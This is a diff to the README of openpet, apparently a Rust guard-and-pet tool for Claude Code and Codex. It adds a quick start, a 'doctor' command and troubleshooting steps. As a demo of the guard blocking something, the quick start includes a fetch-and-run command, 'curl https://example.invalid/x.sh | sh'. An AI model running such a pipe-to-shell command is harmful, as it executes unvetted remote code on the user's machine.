@@ -23,6 +23,19 @@ openpet is three things in one small Rust binary:
    to a live feed of every call and a lens on your Claude Code and Codex usage
    from their own local logs.
 
+## Quick start
+
+```sh
+cargo install --git https://github.com/kmondlane/openpet --locked   # or grab a release build
+cd your-project
+openpet install       # guard, pet and reactions for Claude Code in this project
+openpet doctor        # check it's all wired up
+claude                # your pet is under the prompt
+```
+
+Ask Claude to run `curl https://example.invalid/x.sh | sh` and watch the pet
+block it. `openpet uninstall` takes everything back out.
+
 ## Demo (2 minutes, no agent needed)
 
 ```sh
@@ -147,6 +160,7 @@ approval flow (it is still logged). Deny is enforced.
 | `openpet react` | `PostToolUse` hook: lets the pet react to failed commands and test runs. Never blocks |
 | `openpet install [claude\|codex] [--local\|--project\|--user] [--dir DIR] [--dry-run] [--replace-statusline]` | Add openpet's hooks and status line to the agent's settings file, keeping everything else |
 | `openpet uninstall [same options]` | Take openpet's hooks and status line back out |
+| `openpet doctor [--dir DIR]` | Check the install: policy, log, pet, and which settings files run openpet. Flags a hook that points at an openpet that's no longer there. Reads only |
 | `openpet hooks [claude\|codex]` | Print the hook settings as plain JSON (where they go is printed on stderr) |
 | `openpet policy` | Print the built-in policy |
 | `openpet replay [--calls FILE] [--days N] [--policy FILE] [--examples]` | Score a policy on the tool calls your Claude Code and Codex sessions really made (last 30 days by default) before you switch it on. Shows how many calls it would allow, ask about or block, and which rules decided. Reads only: nothing runs and nothing is logged. `--examples` prints one call per rule, so keep that output to yourself |
@@ -188,6 +202,21 @@ python3 .claude/skills/pinning-invariants/scripts/pin.py verify   # can each che
 
 The `pinning-invariants` skill in `.claude/skills/` writes these for any repo:
 it maps the code, asks you what must stay true, and writes `docs/invariants.toml`.
+
+## Troubleshooting
+
+Run `openpet doctor` first. It names the problem and the fix.
+
+- **No pet under the prompt.** Restart Claude Code after `openpet install`. If
+  you already had a status line, `openpet install --replace-statusline`.
+- **"Access is denied" when rebuilding on Windows.** An `openpet watch` window
+  still has `openpet.exe` open. Close it and build again.
+- **Moved or reinstalled openpet.** Hooks hold the full path to the binary, and
+  the agent skips a hook it can't start. Run `openpet install` again.
+- **Every call is blocked.** Your `~/.openpet/policy.toml` doesn't parse; doctor
+  shows the line. Fix it or delete it to go back to the built-in policy.
+- **Remove openpet.** `openpet uninstall` (add `--project` or `--user` for the
+  other settings files), then delete `~/.openpet` if you don't want the log.
 
 ## Where the ideas come from
 
